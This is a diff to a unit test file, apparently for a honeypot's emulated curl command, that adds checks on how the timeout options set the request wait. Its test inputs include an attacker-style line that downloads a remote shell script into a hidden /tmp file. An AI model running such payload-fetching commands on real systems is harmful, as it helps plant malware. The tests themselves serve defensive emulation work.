@@ -335,14 +335,17 @@ class CurlOptionTests(unittest.TestCase):
         os.rmdir(self.tmpdir)
 
     def _fetched(self, line: bytes, code: int = 200) -> list[str]:
-        """Run a curl line with treq stubbed; return the URLs it asked for."""
+        """Run a curl line with treq stubbed; return the URLs it asked for.
+        The time each request waits for its reply goes to self.timeouts."""
         urls: list[str] = []
+        self.timeouts: list[float] = []
         headers = Headers({b"content-type": [b"text/html"]})
         response = mock.Mock(length=len(self.BODY), code=code, phrase=b"")
         response.headers = headers
 
         def fake_get(url: str, agent: Any = None, **kwargs: Any) -> Any:
             urls.append(url)
+            self.timeouts.append(kwargs["timeout"])
             return defer.succeed(response)
 
         def fake_collect(resp: Any, collector: Any) -> Any:
@@ -363,6 +366,14 @@ class CurlOptionTests(unittest.TestCase):
         self.assertEqual(urls, ["http://8.8.8.8/bin/wi.sh"])
         self.assertEqual(self.tr.value(), self.PROMPT)
         self.assertTrue(self.proto.fs.exists("/tmp/.wi"))
+
+    def test_max_time_sets_the_wait_for_the_reply(self) -> None:
+        self._fetched(b"curl -s -m 20 -o /tmp/.wi http://8.8.8.8/bin/wi.sh\n")
+        self.assertEqual(self.timeouts, [20])
+        self._fetched(b"curl -s --max-time 600 http://8.8.8.8/page\n")
+        self.assertEqual(self.timeouts, [60])
+        self._fetched(b"curl -s --connect-timeout 5 http://8.8.8.8/page\n")
+        self.assertEqual(self.timeouts, [10])
 
     def test_long_timeouts_take_a_value(self) -> None:
         urls = self._fetched(
